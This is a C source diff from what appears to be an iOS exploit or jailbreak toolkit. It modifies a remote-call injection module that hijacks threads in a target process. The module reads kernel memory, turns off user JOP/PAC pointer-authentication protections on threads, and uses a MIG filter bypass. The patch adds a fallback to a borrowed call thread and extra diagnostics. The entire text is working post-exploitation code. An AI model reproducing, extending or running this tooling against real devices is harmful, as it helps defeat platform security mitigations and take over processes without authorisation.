@@ -744,6 +744,7 @@ static uint64_t g_RC_selftestLocalThreadAddr = 0;
 static uint32_t g_RC_disableJopMask = ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT;
 static uint32_t g_RC_verifiedMachineFlagsOff = 0;
 static uint32_t g_RC_verifiedMachineFlagsMask = ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT;
+static bool g_RC_preferBorrowedCallThread = false;
 
 static void rc_current_os_version(char *outBuf, size_t cap)
 {
@@ -2208,6 +2209,19 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
         return 0;
     }
     const uint64_t tSignDone = rc_now_us();
+    uint32_t preCallFlags = 0, postCallFlags = 0, troFlags = 0;
+    if (!terminus_is_active() && off_thread_machine_flags != 0 && gIsPACSupported && !pac_remote_oracle_ready()) {
+        if (is_kaddr_valid(g_RC_callThreadAddr)) {
+            preCallFlags = kread32(g_RC_callThreadAddr + off_thread_machine_flags);
+            if ((preCallFlags & g_RC_disableJopMask) == 0) {
+                (void)rc_disable_user_jop(g_RC_callThreadAddr);
+            }
+            postCallFlags = kread32(g_RC_callThreadAddr + off_thread_machine_flags);
+        }
+        if (is_kaddr_valid(g_RC_trojanThreadAddr)) {
+            troFlags = kread32(g_RC_trojanThreadAddr + off_thread_machine_flags);
+        }
+    }
     rc_prepare_exception_reply(g_RC_callThreadAddr);
     reply_with_state(&exc, &exc.threadState);
 
@@ -2272,7 +2286,7 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
     uint64_t retValue = exc2.threadState.__x[0];
     uint64_t retPC = native_strip(exc2.threadState.__pc);
     if (retPC != FAKE_LR_TROJAN || (name && strcmp(name, "getpid") == 0 && retValue == 0)) {
-        RC_FAIL_DIAG("stable/%s wait2 anomaly pc=0x%llx lr=0x%llx x0=0x%llx exc=%u code=0x%llx/0x%llx call=0x%llx bor=%d",
+        RC_FAIL_DIAG("stable/%s wait2 anomaly pc=0x%llx lr=0x%llx x0=0x%llx exc=%u code=0x%llx/0x%llx call=0x%llx bor=%d f=%x->%x/%x",
                      name ?: "?",
                      (unsigned long long)retPC,
                      (unsigned long long)native_strip(exc2.threadState.__lr),
@@ -2281,7 +2295,8 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
                      (unsigned long long)exc2.codeFirst,
                      (unsigned long long)exc2.codeSecond,
                      (unsigned long long)g_RC_callThreadAddr,
-                     (int)g_RC_borrowedCallThread);
+                     (int)g_RC_borrowedCallThread,
+                     preCallFlags, postCallFlags, troFlags);
         RC_DIAG("stable/%s wait2 anomaly pc=0x%llx lr=0x%llx x0=0x%llx exc=%u",
                 name ?: "?",
                 (unsigned long long)retPC,
@@ -3648,7 +3663,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     bool createdSuspended = false;
     uint64_t skippedUnresumedThreadAddr = 0;
 
-    if (!ios26StubPthread) {
+    if (!ios26StubPthread && !g_RC_preferBorrowedCallThread) {
         // Park the synthetic thread by making FAKE_PC the *start routine*, the
         // way Cyanide and Fl0rk do it. The thread is created suspended, so the
         // kernel itself records PC=0x301 as creation-time state; the first thing
@@ -3805,7 +3820,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
         parkedViaGuard = rc_try_spawn_nsthread_call_thread(
             g_RC_taskAddr, secondExceptionPort, guardCode, useMigFilterBypass);
     }
-    if (!callThreadPort && !parkedViaGuard) {
+    if (!callThreadPort && !parkedViaGuard && !g_RC_preferBorrowedCallThread) {
         if (g_RC_threadList.count < 2) {
             RC_FAIL_DIAG("no inject thread[1] (list=%lu)", (unsigned long)g_RC_threadList.count);
             RC_DIAG("no inject thread[1] — cannot build extra call thread");
@@ -4030,6 +4045,9 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     // `g_RC_success = true` at the end, which used to hand callers a live-looking
     // but broken session (every later objc_msgSend then went nowhere).
     if (!g_RC_success || !g_RC_pid) {
+        if (!g_RC_borrowedCallThread) {
+            g_RC_preferBorrowedCallThread = true;
+        }
         RC_FAIL_DIAG("first stable getpid failed (ok=%d pid=%d call=0x%llx bor=%d)",
                      (int)g_RC_success, g_RC_pid,
                      (unsigned long long)g_RC_callThreadAddr, (int)g_RC_borrowedCallThread);
